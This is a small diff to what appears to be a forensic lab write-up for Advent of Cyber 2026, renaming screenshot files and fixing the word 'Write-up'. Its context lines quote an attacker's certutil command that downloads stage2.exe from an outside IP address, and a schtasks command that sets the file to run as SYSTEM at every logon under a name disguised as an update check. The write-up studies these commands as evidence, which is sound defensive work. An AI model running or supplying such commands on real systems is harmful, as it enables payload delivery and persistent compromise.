@@ -146,7 +146,7 @@ Event Properties → Details → Friendly View → CommandLine
 "C:\Windows\system32\certutil.exe" -urlcache -split -f http://179.197.236.7/stage2.exe C:\Windows\stage2.exe
 ```
 
-![Task 4 - Sysmon Event ID 1 command line showing certutil.exe downloading stage2.exe](./command_line_event_one.png)
+![Task 4 - Sysmon Event ID 1 showing certutil.exe downloading stage2.exe](./command_line_event1.png)
 
 ### Understanding the Command
 
@@ -188,7 +188,7 @@ I searched for the process responsible for creating the scheduled task and inspe
 "C:\Windows\system32\schtasks.exe" /create /sc onlogon /tn WindowsUpdateCheck /tr C:\Windows\stage2.exe /ru SYSTEM /f
 ```
 
-![Task 5 - Sysmon Event ID 1 command line showing scheduled task creation](./task_five_command_line.png)
+![Task 5 - Sysmon Event ID 1 showing scheduled task creation](./task_5_command_line.png)
 
 ### Understanding the Command
 
@@ -298,4 +298,4 @@ By correlating Sysmon process creation and network activity, I reconstructed the
 
 ---
 
-*Writeup by Soulaimane (putbullet) – Advent of Cyber 2026.*
+*Write-up by Soulaimane (putbullet) – Advent of Cyber 2026.*
